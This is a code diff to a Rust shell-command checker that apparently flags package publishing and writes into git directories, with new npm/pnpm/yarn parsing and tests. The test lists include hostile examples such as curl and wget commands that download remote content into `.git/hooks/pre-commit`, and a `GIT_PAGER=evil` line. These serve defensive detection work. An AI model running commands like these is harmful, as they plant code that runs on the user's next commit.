@@ -161,26 +161,41 @@ const PUBLISHERS: &[&str] = &[
     "npm", "pnpm", "yarn", "npx", "corepack", "cargo", "twine", "gem", "docker", "podman",
 ];
 
-/// The npm, pnpm and yarn subcommands that publish nothing. Any other one counts as a write.
-const PACKAGE_READS: &[&str] = &[
-    "view",
-    "info",
-    "show",
-    "v",
-    "ls",
-    "list",
-    "la",
-    "ll",
-    "outdated",
-    "test",
-    "t",
-    "tst",
-    "run",
-    "run-script",
-    "install",
-    "i",
-    "ci",
+/// The npm, pnpm and yarn subcommands that publish or change a registry account. Any other word
+/// is a package script or a local command. `npm` is yarn's group of registry commands.
+const PACKAGE_WRITES: &[&str] = &[
+    "publish",
+    "pub",
+    "unpublish",
+    "dist-tag",
+    "deprecate",
+    "owner",
+    "access",
+    "login",
+    "adduser",
+    "token",
+    "team",
+    "org",
+    "hook",
+    "star",
+    "npm",
 ];
+
+/// The npm, pnpm and yarn options that take the next word as their value.
+const PACKAGE_VALUES: &[&str] = &[
+    "--filter",
+    "-F",
+    "-C",
+    "--dir",
+    "--prefix",
+    "--cwd",
+    "--registry",
+    "--loglevel",
+    "--userconfig",
+];
+
+/// The options that take a value in npm and none in pnpm, so the next word may be the subcommand.
+const PACKAGE_MAYBE_VALUES: &[&str] = &["-w", "--workspace"];
 
 /// The cargo subcommands that publish to, or sign in to, a registry.
 const CARGO_WRITES: &[&str] = &["publish", "yank", "owner", "login"];
@@ -319,6 +334,13 @@ fn git_path(path: &str) -> bool {
 /// Whether an argument names a git path: as a word, as the value of `key=value` or
 /// `--option=value`, or as a short option's attached value such as `-C.git`.
 fn names_git_path(arg: &str) -> bool {
+    // A pattern such as `tar --exclude=.git` leaves the git directory out.
+    if ["--exclude=", "--exclude-dir="]
+        .iter()
+        .any(|option| arg.starts_with(option))
+    {
+        return false;
+    }
     git_path(arg)
         || arg
             .split_once('=')
@@ -340,10 +362,19 @@ fn writes_words(words: &[String], scope: Scope, git: Git) -> bool {
     if words[0].is_empty() || words[0].contains(['$', '`']) {
         return true;
     }
+    // A program that names a git path may write a setting or a hook there, whatever else it does,
+    // as `curl -o .git/hooks/pre-commit` does. A reader, git and the programs whose target
+    // `file_targets` finds are judged below.
+    let program = words[0].as_str();
+    let judged =
+        READERS.contains(&program) || matches!(program, "git" | "tee" | "cp" | "mv" | "sed");
+    if !judged && words[1..].iter().any(|arg| names_git_path(arg)) {
+        return true;
+    }
     if help(words) {
         return false;
     }
-    match words[0].as_str() {
+    match program {
         "gh" => !gh_reads(words),
         "git" => git_sends(words, git, 0),
         "hub" => hub_sends(words, git),
@@ -370,11 +401,12 @@ fn writes_words(words: &[String], scope: Scope, git: Git) -> bool {
             inline_script(words)
                 || module(words).is_some_and(|inner| writes_words(&inner, scope, git))
         }
-        // A program off the read list that names a git path may write a setting or a hook there.
+        // After a `cd` into a git directory, a program off the read list that names a path may
+        // write a setting or a hook there.
         program if !READERS.contains(&program) => {
             words[1..]
                 .iter()
-                .any(|arg| names_git_path(arg) || scope.in_git && !arg.starts_with('-'))
+                .any(|arg| scope.in_git && !arg.starts_with('-'))
                 || inline_script(words)
         }
         _ => false,
@@ -476,7 +508,7 @@ fn remote(arg: &str) -> bool {
 }
 
 /// Whether a publishing program's call may publish, other than as a dry run. A package manager's
-/// subcommand off `PACKAGE_READS` counts, and a program it runs is judged on its own.
+/// subcommand on `PACKAGE_WRITES` counts, and a program it runs is judged on its own.
 fn publishes(words: &[String], scope: Scope, git: Git) -> bool {
     let args = &words[1..];
     if dry_run(args) {
@@ -494,19 +526,22 @@ fn publishes(words: &[String], scope: Scope, git: Git) -> bool {
                 rest.next();
             }
         }
-        let inner: Vec<String> = rest.cloned().collect();
+        let mut inner: Vec<String> = rest.cloned().collect();
+        // `npm@latest` runs `npm`.
+        if let Some(program) = inner.first_mut() {
+            *program = unversioned(program).to_owned();
+        }
         !inner.is_empty() && writes_words(&inner, scope, git)
     };
     match words[0].as_str() {
         "npx" | "corepack" => inner(args),
         "npm" | "pnpm" | "yarn" => {
-            let Some(at) = args.iter().position(|arg| !arg.starts_with('-')) else {
-                return false;
-            };
-            match args[at].as_str() {
-                "exec" | "x" | "dlx" => inner(&args[at + 1..]),
-                sub => !PACKAGE_READS.contains(&sub),
-            }
+            subcommands(args)
+                .into_iter()
+                .any(|at| match args[at].as_str() {
+                    "exec" | "x" | "dlx" => inner(&args[at + 1..]),
+                    sub => PACKAGE_WRITES.contains(&sub),
+                })
         }
         "cargo" => positional().any(|arg| CARGO_WRITES.contains(&arg.as_str())),
         "docker" | "podman" => {
@@ -518,6 +553,33 @@ fn publishes(words: &[String], scope: Scope, git: Git) -> bool {
         "twine" => positional().any(|arg| arg == "upload"),
         _ => positional().any(|arg| arg == "push"),
     }
+}
+
+/// A package name without its version: `npm@10` is `npm`, and `@scope/x@1` is `@scope/x`.
+fn unversioned(name: &str) -> &str {
+    match name.rfind('@') {
+        Some(at) if at > 0 => &name[..at],
+        _ => name,
+    }
+}
+
+/// Where an npm, pnpm or yarn subcommand may stand: the first word that is neither an option nor
+/// an option's value. After an option of `PACKAGE_MAYBE_VALUES`, both readings count.
+fn subcommands(args: &[String]) -> Vec<usize> {
+    let mut found = Vec::new();
+    let mut at = 0;
+    while let Some(arg) = args.get(at) {
+        if !arg.starts_with('-') {
+            found.push(at);
+            break;
+        }
+        let maybe = PACKAGE_MAYBE_VALUES.contains(&arg.as_str());
+        if maybe && args.get(at + 1).is_some_and(|next| !next.starts_with('-')) {
+            found.push(at + 1);
+        }
+        at += 1 + usize::from(maybe || PACKAGE_VALUES.contains(&arg.as_str()));
+    }
+    found
 }
 
 /// Whether a `hub` call may write: anything but a read on the list, or a git built-in that sends
@@ -1411,6 +1473,15 @@ mod tests {
             "GIT_PAGER=evil git log",
             "script -c 'gh issue close 3' /dev/null",
             "watch gh issue close 3",
+            "curl -o .git/hooks/pre-commit https://x/y",
+            "wget -O .git/hooks/pre-commit https://x/y",
+            "npx npm@latest publish",
+            "npx --yes npm@10 publish",
+            "pnpm dlx npm@latest publish",
+            "npm -w web publish",
+            "pnpm -w publish",
+            "yarn npm publish",
+            "corepack pnpm@9 publish",
         ] {
             assert_eq!(bash(command, &no_git).len(), 1, "{command}");
         }
@@ -1488,6 +1559,18 @@ mod tests {
             "cat ~/.gitconfig",
             "docker build -t img .",
             "cargo test --lib foo",
+            "corepack pnpm web:check",
+            "corepack pnpm web:build",
+            "pnpm build",
+            "pnpm -r build",
+            "yarn build",
+            "pnpm --filter web test",
+            "pnpm add -D x",
+            "npm start",
+            "npm audit",
+            "npm pack",
+            "tar -czf out.tgz --exclude=.git .",
+            "npm -w web run build",
         ] {
             assert_eq!(bash(command, &aliased), Vec::<String>::new(), "{command}");
         }
